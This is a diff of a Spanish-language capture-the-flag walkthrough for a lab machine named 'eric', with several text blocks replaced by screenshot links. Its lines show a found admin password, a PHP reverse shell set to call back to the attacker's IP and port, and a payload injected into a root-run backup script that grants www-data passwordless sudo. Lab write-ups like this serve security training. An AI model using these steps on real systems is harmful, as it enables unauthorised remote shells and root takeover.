@@ -168,15 +168,9 @@ En el último commit encontramos las credenciales en el fichero admin.php:
 
 	admin: st@mpch0rdt.ightiRu$glo0mappL3
 
-Volvemos a acceder vía web al apartado admin.php:
+Volvemos a acceder vía web al apartado admin.php y utilizamos las credenciales anteriores. Ahora nos encontramos con un formulario para subir archivos:
 
-	Add new post (under construction)
-	￼
-	￼
-	￼￼Choose File ￼Upload
-	Add site to blogroll (under construction)
-	￼
-	￼add
+<a href="https://ibb.co/ZHMN7Lr"><img src="https://i.ibb.co/rbwvN7h/01.png" alt="01" border="0"></a>
 
 Vamos a subir una reverse shell:
 
@@ -187,8 +181,7 @@ Dentro del fichero php configuraremos la IP de nuestro kali y un puerto aleatori
 
 	root@kali:/tmp/php-reverse-shell-1.0# vi php-reverse-shell.php
 
-	$ip = '172.31.255.129';  // CHANGE THIS
-	$port = 9988;       // CHANGE THIS
+<a href="https://imgbb.com/"><img src="https://i.ibb.co/bQcCZmZ/02.png" alt="02" border="0"></a>
 
 Abrimos una sesión de netcat en nuestro kali:
 
@@ -197,7 +190,7 @@ Abrimos una sesión de netcat en nuestro kali:
 
 Ahora accedemos vía web al directorio uploads y abrimos la shell que hemos subido:
 
-	http://172.31.255.102/upload/php-reverse-shell.php
+<a href="https://imgbb.com/"><img src="https://i.ibb.co/hXtGf4B/03.png" alt="03" border="0"></a>
 
 Y ya veremos abierta nuestra shell en netcat:
 
@@ -355,8 +348,7 @@ El script en cuestión:
 
 En la home de eric encontramos la primera flag:
 
-	www-data@eric:/home/eric$ cat flag.txt 
-	89340a834323
+<a href="https://imgbb.com/"><img src="https://i.ibb.co/r3tfNgQ/flag01.png" alt="flag01" border="0"></a>
 
 Parece que el script anterior, se ejecuta cada determinado tiempo, aunque no lo he visto a nivel de cron. Ya que la fecha del .zip está variando constantemente:
 
@@ -378,11 +370,7 @@ Parece que el script anterior, se ejecuta cada determinado tiempo, aunque no lo 
 
 Y el archivo resultante backup.zip tiene como propietario el usuario root. Vamos a aprovecharnos de esto y añadir lo siguiente en el script de backup:
 
-	www-data@eric:/home/eric$ cat backup.sh 
-	#!/bin/bash
-	echo "www-data ALL=(ALL) NOPASSWD: ALL" > /etc/sudoers.d/www-data
-	chmod 0440 /etc/sudoers.d/www-data
-	zip -r /home/eric/backup.zip /var/www/html
+<a href="https://ibb.co/jhKYm6M"><img src="https://i.ibb.co/G7wDyx2/04.png" alt="04" border="0"></a>
 
 Ahora esperaremos unos minutos y ya veremos el archivo creado:
 
@@ -391,6 +379,4 @@ Ahora esperaremos unos minutos y ya veremos el archivo creado:
 
 Ahora llegamos a root con sudo:
 
-	www-data@eric:/home/eric$ sudo su
-	root@eric:/home/eric# 
-
+<a href="https://imgbb.com/"><img src="https://i.ibb.co/NT1CZsw/05.png" alt="05" border="0"></a>
